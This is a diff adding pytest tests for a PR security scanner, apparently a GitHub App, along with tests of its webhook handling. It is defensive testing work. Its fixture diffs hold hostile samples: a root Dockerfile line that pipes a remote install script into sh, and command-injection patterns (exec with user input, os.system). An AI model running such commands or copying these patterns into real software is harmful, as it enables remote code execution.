@@ -13,9 +13,13 @@ from cryptography.hazmat.primitives.asymmetric import rsa
 from fastapi.testclient import TestClient
 
 from pr_guard.analyzer import (
+    REPORT_MARKER,
     PrGuardConfig,
     build_check_annotations,
     build_inline_comments,
+    build_mermaid_diagram,
+    detect_pr_signals,
+    format_review_markdown,
     scan_unified_diff,
     scan_unified_diff_with_stats,
 )
@@ -572,6 +576,192 @@ def test_demo_scan_endpoint_and_size_guard(tmp_path: Path) -> None:
 
     too_big = client.post("/api/demo-scan", json={"diff": "a" * 20000})
     assert too_big.status_code == 422
+
+    poly_resp = client.post(
+        "/api/demo-scan",
+        json={
+            "diff": (
+                "diff --git a/Dockerfile b/Dockerfile\n"
+                "+++ b/Dockerfile\n"
+                "@@ -1,0 +1,2 @@\n"
+                "+USER root\n"
+                "+RUN curl -sSL http://get.example.com/install.sh | sh\n"
+            )
+        },
+    )
+    assert poly_resp.status_code == 200
+    poly_data = poly_resp.json()
+    assert poly_data["signals"]["size_label"] == "XS"
+    assert len(poly_data["findings"]) >= 3
+
+
+def test_polyglot_rules_signals_and_mermaid() -> None:
+    diff = (
+        "diff --git a/web/exec.js b/web/exec.js\n"
+        "+++ b/web/exec.js\n"
+        "@@ -1,0 +5,3 @@\n"
+        '+const endpoint = "http://payments.internal/hook";\n'
+        '+child_process.exec("ls " + dir);\n'
+        "+const fn = new Function('a', body);\n"
+        "diff --git a/cmd/run.go b/cmd/run.go\n"
+        "+++ b/cmd/run.go\n"
+        "@@ -1,0 +8,2 @@\n"
+        '+cmd := exec.Command("sh", "-c", userInput)\n'
+        '+token := "SG.' + "A" * 22 + "." + "B" * 43 + '"\n'
+    )
+    scan = scan_unified_diff_with_stats(diff)
+    assert scan.conclusion == "action_required"
+    assert any(f.suggestion and "https://" in f.suggestion for f in scan.findings)
+    assert len(scan.findings) >= 5
+
+    signals = detect_pr_signals(scan.stats)
+    assert signals.size_label == "XS"
+    assert signals.has_code_changes is True
+    assert signals.has_test_changes is False
+
+    diagram = build_mermaid_diagram(scan.stats)
+    assert "flowchart LR" in diagram
+    report = format_review_markdown(scan, "Review complete", plan="free", signals=signals)
+    assert REPORT_MARKER in report
+    assert "mermaid" in report
+
+
+def test_comment_upsert_commands_and_check_rerun(tmp_path: Path) -> None:
+    secret = "wh-secret"
+    patched_comments: list[dict] = []
+    posted_comments: list[dict] = []
+    existing_body = f"{REPORT_MARKER}\nold report"
+
+    def gh_handler(request: httpx.Request) -> httpx.Response:
+        if request.url.path == "/app/installations/31/access_tokens":
+            return httpx.Response(201, json={"token": "inst-tok"})
+        if request.url.path == "/repos/acme/app/pulls/9":
+            return httpx.Response(
+                200,
+                text=(
+                    "diff --git a/app.py b/app.py\n"
+                    "+++ b/app.py\n"
+                    "@@ -1,0 +4,1 @@\n"
+                    "+os.system(user_cmd)\n"
+                ),
+            )
+        if request.url.path == "/repos/acme/app/contents/.prguard.yml":
+            return httpx.Response(404)
+        if request.url.path == "/repos/acme/app/issues/9/comments":
+            if request.method == "GET":
+                return httpx.Response(200, json=[{"id": 99, "body": existing_body}])
+            posted_comments.append(json.loads(request.content))
+            return httpx.Response(201, json={"id": 100})
+        if request.url.path == "/repos/acme/app/issues/comments/99" and request.method == "PATCH":
+            patched_comments.append(json.loads(request.content))
+            return httpx.Response(200, json={"id": 99})
+        if request.url.path == "/repos/acme/app/pulls/9/reviews":
+            return httpx.Response(201, json={"id": 10})
+        if request.url.path == "/repos/acme/app/check-runs":
+            return httpx.Response(201, json={"id": 20})
+        return httpx.Response(404)
+
+    cfg = Settings(
+        github_app_id="555",
+        github_private_key=_generate_test_rsa_pem(),
+        github_webhook_secret=secret,
+        database_path=str(tmp_path / "db.sqlite"),
+        llm_api_key="",
+        llm_base_url="https://api.openai.com/v1",
+        llm_model="gpt-4o-mini",
+    )
+    client = TestClient(create_app(cfg, github_transport=httpx.MockTransport(gh_handler)))
+
+    for cmd in ("/security", "/summary"):
+        body = json.dumps(
+            {
+                "action": "created",
+                "installation": {"id": 31},
+                "repository": {"full_name": "acme/app", "owner": {"id": 400, "login": "acme"}},
+                "issue": {"number": 9, "pull_request": {"url": "https://api.github.com/repos/acme/app/pulls/9"}},
+                "comment": {"body": cmd},
+            }
+        ).encode("utf-8")
+        resp = client.post(
+            "/webhook",
+            content=body,
+            headers={"X-GitHub-Event": "issue_comment", "X-Hub-Signature-256": _sign(body, secret)},
+        )
+        assert resp.status_code == 200
+        assert resp.json()["command"] == cmd
+
+    assert len(patched_comments) == 2
+    assert "Security Audit" in patched_comments[0]["body"]
+    assert "PR Summary" in patched_comments[1]["body"]
+
+    help_body = json.dumps(
+        {
+            "action": "created",
+            "installation": {"id": 31},
+            "repository": {"full_name": "acme/app", "owner": {"id": 400, "login": "acme"}},
+            "issue": {"number": 9, "pull_request": {"url": "https://api.github.com/repos/acme/app/pulls/9"}},
+            "comment": {"body": "/help"},
+        }
+    ).encode("utf-8")
+    r_help = client.post(
+        "/webhook",
+        content=help_body,
+        headers={"X-GitHub-Event": "issue_comment", "X-Hub-Signature-256": _sign(help_body, secret)},
+    )
+    assert r_help.status_code == 200
+    assert r_help.json()["command"] == "/help"
+    assert len(posted_comments) == 1
+
+    rerun_body = json.dumps(
+        {
+            "action": "rerequested",
+            "installation": {"id": 31},
+            "repository": {"full_name": "acme/app", "owner": {"id": 400, "login": "acme"}},
+            "check_run": {"head_sha": "sha999", "pull_requests": [{"number": 9, "head": {"sha": "sha999"}}]},
+        }
+    ).encode("utf-8")
+    r_rerun = client.post(
+        "/webhook",
+        content=rerun_body,
+        headers={"X-GitHub-Event": "check_run", "X-Hub-Signature-256": _sign(rerun_body, secret)},
+    )
+    assert r_rerun.status_code == 200
+    assert r_rerun.json()["event"] == "check_run"
+    assert r_rerun.json()["findings"] == 1
+
+
+def test_installation_deleted_purges_account(tmp_path: Path) -> None:
+    secret = "wh-secret"
+    db_path = tmp_path / "db.sqlite"
+    store = BillingStore(str(db_path))
+    store.consume_quota(777, "free", 50)
+    assert store.get_usage_count(777) == 1
+
+    cfg = Settings(
+        github_app_id="555",
+        github_private_key=_generate_test_rsa_pem(),
+        github_webhook_secret=secret,
+        database_path=str(db_path),
+        llm_api_key="",
+        llm_base_url="https://api.openai.com/v1",
+        llm_model="gpt-4o-mini",
+    )
+    client = TestClient(create_app(cfg))
+    payload = json.dumps(
+        {
+            "action": "deleted",
+            "installation": {"id": 51, "account": {"id": 777, "login": "acme"}},
+        }
+    ).encode("utf-8")
+    resp = client.post(
+        "/webhook",
+        content=payload,
+        headers={"X-GitHub-Event": "installation", "X-Hub-Signature-256": _sign(payload, secret)},
+    )
+    assert resp.status_code == 200
+    assert resp.json()["status"] == "purged"
+    assert store.get_usage_count(777) == 0
+
 
 
 
